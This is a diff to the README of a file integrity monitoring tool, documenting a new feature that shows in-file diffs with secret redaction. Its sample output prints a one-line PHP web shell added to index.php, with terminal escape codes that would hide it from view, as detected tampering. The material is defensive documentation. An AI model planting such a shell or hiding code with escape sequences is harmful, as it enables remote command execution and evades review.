@@ -27,6 +27,7 @@ ADDED         backdoor.php  (file)
 3. **`fim update`** accepts the current state as the new trusted baseline, after you've reviewed the changes.
 4. **`fim watch`** reports changes live, within about a second of them happening.
 5. **`--alert`** sends the news to your desktop, Discord, Slack, any webhook, or email.
+6. **`--diff`** shows *what* changed inside text files, not just that they changed.
 
 ### The part most tutorials skip: protecting the baseline
 
@@ -117,7 +118,44 @@ Watching demo-site using instant change notifications. Press Ctrl+C to stop.
   keeps using the trusted copy it loaded at startup
 - `--json` prints one JSON object per line, for other tools
 
-### 6. Get alerts
+### 6. See what changed inside files
+
+Tell `init` which text files to keep trusted copies of:
+
+```bash
+python -m fim init demo-site --force --diff '*.conf' --diff '*.php'
+```
+
+Then `check` and `watch` show a diff for those files:
+
+```text
+MODIFIED      config/app.conf  (54 -> 51 bytes)
+    -debug=false
+    -listen=127.0.0.1
+    -db_password=[REDACTED]
+    +debug=true
+    +listen=0.0.0.0
+    +db_password=[REDACTED]
+MODIFIED      index.php  (20 -> 58 bytes)
+    +<?php system($_GET["c"]); ?>\x1b[1A\x1b[2K
+```
+
+Keeping copies of files raises security questions, so:
+
+- **Opt-in, small text files only** (up to 256 KB). Binary files are still checked by fingerprint, just without a diff
+- **Secrets are redacted:** values next to words like `password`, `secret`, `token` or `api_key` show as
+  `[REDACTED]`, so you see that they changed without the diff revealing them
+- **Copies are private and checked:** they're stored readable only by you, each named by its own SHA-256, and
+  re-hashed before use. If someone edits a copy to make a malicious change look harmless, it's refused
+- **Hidden text can't hide:** terminal control codes in a file (an attacker's trick to erase a line from your
+  screen) are shown as visible `\x1b...` markers instead of being obeyed
+- **Not in alerts by default:** add `--alert-diffs` to include diffs in Discord, Slack or email messages
+- `update` replaces the copies with the new trusted versions and deletes the old ones, along with any old secrets in them
+
+The copies live in a folder next to the baseline (`fim-baseline.json.content`). It's git-ignored, but treat it like
+the files it copies.
+
+### 7. Get alerts
 
 Add `--alert` to `watch` or `check` (repeat it for several destinations). Secrets such as webhook links and
 passwords come from **environment variables**. They're never typed as options, because options end up in your
@@ -162,7 +200,7 @@ MODIFIED config/app.conf (12 -> 11 bytes)
 17 * * * *  cd /path/to/file-integrity-monitor && FIM_DISCORD_WEBHOOK=... python3 -m fim check -b /path/to/fim-baseline.json --alert discord
 ```
 
-### 7. Accept real changes
+### 8. Accept real changes
 
 ```bash
 python -m fim update          # shows the changes and asks you to type 'yes'
@@ -175,7 +213,9 @@ python -m fim update          # shows the changes and asks you to type 'yes'
 | `init FOLDER --ignore '*.log' --ignore 'cache/'` | Skip files or folders that change all the time |
 | `check --json`, `watch --json` | Machine-readable output |
 | `watch --poll --interval 5` | Re-scan every 5 seconds instead of using change notifications |
+| `init --diff PATTERN` | Keep trusted copies of matching text files, to show what changed (repeatable) |
 | `--alert WHERE`, `--alert-window N` | Send alerts; group those within N seconds (default 10) |
+| `--alert-diffs` | Include diffs in alerts (off by default) |
 | `alert-test --alert WHERE` | Send a test alert |
 | `-b FILE` | Use a baseline somewhere other than `./fim-baseline.json` |
 | `--key FILE`, or `FIM_KEY_FILE` | Use a key somewhere other than your user config folder |
@@ -203,11 +243,13 @@ file-integrity-monitor/
 │   ├── compare.py     # what changed, and which permission changes are risky
 │   ├── watch.py       # live watching: OS events or polling, re-verified against the baseline
 │   ├── alerts.py      # desktop, Discord, Slack, webhook and email alerts, batched and escaped
+│   ├── content.py     # trusted copies and diffs: verified, redacted, cleaned
 │   └── cli.py         # init / check / update
 ├── tests/
 │   ├── test_fim.py    # every change type, every tamper attempt
 │   ├── test_watch.py  # live watching, including real OS change events
-│   └── test_alerts.py # batching, escaping malicious names, https and email encryption
+│   ├── test_alerts.py # batching, escaping malicious names, https and email encryption
+│   └── test_content.py # diffs: redaction, tampered copies, hidden escape codes
 └── docs/BUILD_LOG.md  # step-by-step build notes
 ```
 
